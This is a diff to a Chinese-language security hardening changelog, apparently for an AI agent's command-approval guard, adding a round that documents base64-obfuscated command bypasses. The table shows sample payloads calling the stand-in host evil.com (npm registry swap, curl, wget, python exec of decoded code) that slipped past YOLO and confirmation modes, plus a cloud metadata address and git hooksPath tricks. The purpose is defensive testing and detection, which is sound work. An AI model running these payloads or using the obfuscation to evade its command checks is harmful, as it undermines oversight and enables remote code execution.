@@ -53,9 +53,31 @@
 （`_posture_machine` / fail-loud 段落），与已推送分支不一致。已替换为分支版并
 重跑全套，结论不变——**远端分支从未包含该污染**。
 
+## 第四轮完善（命令替换里的混淆载荷）
+
+复核 18 种形态，找到 1 类实锤：**命令替换 + 解码器 + base64 blob** 让真实载荷
+完全不出现在命令文本里。
+
+| 载荷 | 修复前 |
+|---|---|
+| `bash -c "$(echo <b64 of `npm --registry http://evil.com install lodash`> \| base64 -d)"` | 严格模式 std 兜 / **YOLO 与确认通道全放行** |
+| `curl $(echo ZXZpbC5jb20= \| base64 -d)` | 同上（解码出 `evil.com`） |
+| `wget $(echo ZXZpbC5jb20veC5zaA== \| base64 -d)` / `python3 -c "exec(base64.b64decode(...))"` / `sh -c "$(printf ... \| base64 -d)"` | 同上 |
+
+**修法**：新增 `DECODER_RE`（`base64 -d`/`--decode`/`b64decode`/`openssl base64 -d`/
+`xxd -r`/`atob`/`fromhex`）与 `B64_BLOB_RE`（最短 8 字符，覆盖短域名 blob）。
+`decoded_payloads()` 只在含显式解码器时解码，且结果必须可打印并命中
+`PAYLOADISH_RE`（命令词/域名/URL 特征）才纳入；解码产物与命令文本合流后一起跑
+registry / state_write / egress 判定，并作为额外段跑全套 deny 判据。
+证书、图片、纯打印等正常 base64 用途不具特征，实测零误杀。
+
+复核中同时确认：`bash /tmp/evil.sh`（恶意脚本内容）由既有 TOCTOU 阶段拦下，
+`source`/`.` 形态由红线拦下，IPv4-mapped IPv6 `::ffff:169.254.169.254`、
+IPv6 唯一本地、`git config core.hooksPath` 等形态均已被既有层覆盖，未重复修。
+
 ## 验证
 
-- `tests/test_security_audit_hardening.py`：**53 passed**（主路径拦截、良性基线、
+- `tests/test_security_audit_hardening.py`：**62 passed**（主路径拦截、良性基线、
   判定面自身、账本完整性、`-C` / `include` / `.npmrc` 投毒，以及针对本补丁的
   12 条对抗性复核：registry 写法变体、home 侧配置、6 层 include、blobs symlink
   逃逸、解析 IP 端口策略、官方源豁免）。
